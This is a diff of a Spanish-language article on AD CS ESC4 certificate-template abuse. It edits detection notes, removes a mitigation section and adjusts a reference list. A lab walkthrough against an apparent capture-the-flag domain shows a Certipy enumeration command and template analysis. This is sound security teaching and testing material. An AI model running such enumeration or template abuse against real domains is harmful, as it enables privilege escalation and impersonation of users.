+El cambio de propietario pide un matiz, porque [el procedimiento que documenta Microsoft](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc725621%28v=ws.10%29) para quien tiene delegada una plantilla empieza precisamente por tomar posesión de ella, así que esa alerta solo tiene sentido con la lista del equipo de la PKI delante.
 
 Para la parte preventiva, Microsoft Defender for Identity incluye dos [evaluaciones de postura](https://learn.microsoft.com/en-us/defender-for-identity/security-posture-assessments/certificates) dedicadas a ESC4, una para la DACL de las plantillas y otra para su propietario, que avisan cuando un grupo integrado sin privilegios (como `Authenticated Users` o `Domain Users`) tiene permisos que permiten cambiar la plantilla.
-
-## Mitigación
-
-Como el abuso nace de un permiso de control en manos de quien no debería tenerlo, la medida principal es **revisar el propietario y la DACL de todas las plantillas** y dejar el control solo a `Domain Admins`, `Enterprise Admins` y, si existe, a un grupo dedicado a la PKI. Ese grupo y sus miembros tienen que tratarse con el mismo cuidado que un administrador del dominio, porque quien puede escribir en una plantilla publicada puede obtener un certificado a nombre de cualquiera, y eso incluye a los equipos de soporte o de mantenimiento en los que se delega la gestión de las plantillas.
-
-Las protecciones de la propia plantilla (la aprobación de un responsable, las firmas autorizadas o un permiso de inscripción restringido) no mitigan ESC4, ya que son justo los atributos que el permiso de control deja reescribir. Lo que sí reduce la exposición es retirar de la CA las plantillas que no se utilizan, puesto que una plantilla sin publicar no se puede explotar por esta vía, y activar la auditoría de escritura en el contenedor de plantillas para que cualquier cambio quede registrado. Cuando se detecta una plantilla modificada, además de restaurarla hay que revisar en la base de datos de la CA qué certificados se emitieron mientras estuvo así y revocarlos.
 
 ## Caso de uso: identificación y explotación
 
@@ -576,7 +588,7 @@ KRB5CCNAME=c.roberts.ccache certipy-ad find -stdout -k -target dc1.ping.htb -dc-
 
 ![certipy-ad find: configuración y permisos de la plantilla SmartcardAuthentication](image-20261129-102314.png)
 
-La CA `ping-DC1-CA` publica la plantilla, que está habilitada y admite autenticación de cliente (`Client Authentication: True`) sin aprobación de un responsable ni firmas autorizadas. Con eso cumple dos de las cuatro condiciones de ESC1. Faltan la del titular, porque `Enrollee Supplies Subject` aparece como `False` y los indicadores de `Certificate Name Flag` hacen que la CA lo construya a partir de la cuenta que solicita el certificado, y la de inscripción, limitada a `Domain Admins` y `Enterprise Admins`.
+La CA `ping-DC1-CA` publica la plantilla, que está habilitada y admite autenticación de cliente (`Client Authentication: True`) sin aprobación de un responsable ni firmas autorizadas. Con eso cumple dos de las cuatro condiciones. Faltan la del titular, porque `Enrollee Supplies Subject` aparece como `False` y los indicadores de `Certificate Name Flag` hacen que la CA lo construya a partir de la cuenta que solicita el certificado, y la de inscripción, limitada a `Domain Admins` y `Enterprise Admins`.
 
 | Condición | Valor en PingPong |
 |---|---|
@@ -660,8 +672,9 @@ Para practicar la técnica sin montar la configuración a mano, dos proyectos p�
 - [ESC4 en la documentación de Certify](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/esc4-vulnerable-certificate-template-access-control)
 - [Referencia de comandos de Certify](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/1-command-overview)
 - [ESC1 en la documentación de Certify](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/esc1-misconfigured-client-authentication)
-- [ESC1 y ESC4 en la wiki de Certipy](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
+- [ESC4 en la wiki de Certipy](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
 - [Certipy 5.1.0, con el SID opcional en la configuración por defecto de ESC4](https://github.com/ly4k/Certipy/releases/tag/5.1.0)
+- [Certipy fails to detect Write access to template, incidencia 353 de Certipy](https://github.com/ly4k/Certipy/issues/353)
 - [La relación ADCSESC4 en la documentación de BloodHound](https://bloodhound.specterops.io/resources/edges/adcs-esc4)
 - [La relación ADCSESC1 en la documentación de BloodHound](https://bloodhound.specterops.io/resources/edges/adcs-esc1)
 - [La relación WritePKINameFlag en la documentación de BloodHound](https://bloodhound.specterops.io/resources/edges/write-pki-name-flag)
@@ -672,15 +685,14 @@ Para practicar la técnica sin montar la configuración a mano, dos proyectos p�
 - [ESC4 en InternalAllTheThings](https://swisskyrepo.github.io/InternalAllTheThings/active-directory/ad-adcs-esc04/)
 - [GOAD - part 6 - ADCS, de Mayfly](https://mayfly277.github.io/posts/GOADv2-pwning-part6/)
 - [ADCS: Playing with ESC4, de Matthew Creel en Fortalice (copia en archive.org)](https://web.archive.org/web/20250114160034/https://www.fortalicesolutions.com/posts/adcs-playing-with-esc4)
-- [modifyCertTemplate](https://github.com/fortalice/modifyCertTemplate)
 - [Abusing Weak ACL on Certificate Templates, de daem0nc0re](https://github.com/daem0nc0re/Abusing_Weak_ACL_on_Certificate_Templates)
 - [StandIn, de FuzzySecurity](https://github.com/FuzzySecurity/StandIn)
 - [AD CS: The Certified Pre-Owned Attacks, en HTTP418 InfoSec](https://http418infosec.com/ad-cs-the-certified-pre-owned-attacks)
 - [Abusing Active Directory Certificate Services - Part 2, de Black Hills Information Security](https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-2/)
 - [AD CS 102: How to Detect and Mitigate ESC4 Attacks, de BeyondTrust](https://www.beyondtrust.com/blog/entry/esc4-attacks)
 - [Certipy 2.0, de Oliver Lyak](https://research.ifcr.dk/certipy-2-0-bloodhound-new-escalations-shadow-credentials-golden-certificates-and-more-34d1c26f0dc6)
-- [PSPKIAudit](https://github.com/GhostPack/PSPKIAudit)
 - [bloodyAD](https://github.com/CravateRouge/bloodyAD)
+- [Administering Certificate Templates, de Microsoft](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc725621%28v=ws.10%29)
 - [El contenedor de plantillas en MS-WCCE, de Microsoft](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44)
 - [El atributo msPKI-Certificate-Name-Flag en MS-CRTD, de Microsoft](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-crtd/1192823c-d839-4bc3-9b6b-fa8c53507ae1)
 - [El atributo msPKI-Enrollment-Flag en MS-CRTD, de Microsoft](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-crtd/ec71fd43-61c2-407b-83c9-b52272dec8a1)
